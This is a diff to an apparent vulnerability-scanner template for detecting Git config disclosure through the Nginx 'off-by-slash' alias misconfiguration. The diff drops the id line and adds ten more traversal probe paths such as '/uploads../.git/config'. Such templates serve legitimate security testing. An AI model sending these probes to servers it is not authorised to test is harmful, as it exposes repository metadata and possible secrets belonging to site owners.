@@ -1,5 +1,3 @@
-id: git-config-nginxoffbyslash
-
 info:
   name: Git Config Disclosure via Nginx Off-by-Slash
   author: organiccrap
@@ -24,6 +22,16 @@ requests:
       - '{{BaseURL}}/events../.git/config'
       - '{{BaseURL}}/media../.git/config'
       - '{{BaseURL}}/lib../.git/config'
+      - '{{BaseURL}}/public../.git/config'
+      - '{{BaseURL}}/uploads../.git/config'
+      - '{{BaseURL}}/downloads../.git/config'
+      - '{{BaseURL}}/fonts../.git/config'
+      - '{{BaseURL}}/scripts../.git/config'
+      - '{{BaseURL}}/styles../.git/config'
+      - '{{BaseURL}}/vendor../.git/config'
+      - '{{BaseURL}}/build../.git/config'
+      - '{{BaseURL}}/dist../.git/config'
+      - '{{BaseURL}}/resources../.git/config'
     headers:
       User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55.0
     matchers:
